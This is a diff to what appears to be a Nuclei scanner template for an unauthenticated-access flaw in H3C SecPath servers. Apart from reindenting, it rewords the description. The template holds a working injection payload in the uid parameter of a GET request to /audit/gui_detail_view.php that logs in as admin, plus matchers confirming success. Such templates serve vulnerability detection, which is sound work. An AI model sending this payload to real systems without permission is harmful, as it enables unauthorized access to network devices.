@@ -4,7 +4,7 @@ info:
   name: H3C Server - Unauthenticated Access
   author: ritikchaddha
   severity: high
-  description: H3C server was able to be accessed with no authentication requirements in place.
+  description: An H3C server is accessible without requiring a login. This critical security gap allows unauthorized access, risking data and system integrity. The IT team should immediately enable strong authentication for this server.
   classification:
     cpe: cpe:2.3:h:h3c:secpath_f5060:*:*:*:*:*:*:*:*
   metadata:
@@ -17,21 +17,21 @@ info:
   tags: h3c,default-login,unauth,misconfig,vuln
 
 http:
-  - method: GET
-    path:
-      - "{{BaseURL}}/audit/gui_detail_view.php?token=1&id=%5C&uid=%2Cchr(97))%20or%201:%20print%20chr(121)%2bchr(101)%2bchr(115)%0d%0a%23&login=admin"
+- method: GET
+  path:
+  - "{{BaseURL}}/audit/gui_detail_view.php?token=1&id=%5C&uid=%2Cchr(97))%20or%201:%20print%20chr(121)%2bchr(101)%2bchr(115)%0d%0a%23&login=admin"
 
-    matchers-condition: and
-    matchers:
-      - type: word
-        part: body
-        words:
-          - "admin"
-          - "审计管理员"
-          - "错误的id"
-        condition: and
+  matchers-condition: and
+  matchers:
+  - type: word
+    part: body
+    words:
+    - "admin"
+    - "审计管理员"
+    - "错误的id"
+    condition: and
 
-      - type: status
-        status:
-          - 200
+  - type: status
+    status:
+    - 200
 # digest: 4a0a00473045022043192796653f426968858547f264204ba35e7c76b6fa9eade85d211aca312a63022100fe83e26b40cdd4af9874fb1c0c3de8a0682e34d8cc0806f3e533781b7a727524:922c64590222798bb761d5b6d8e72950
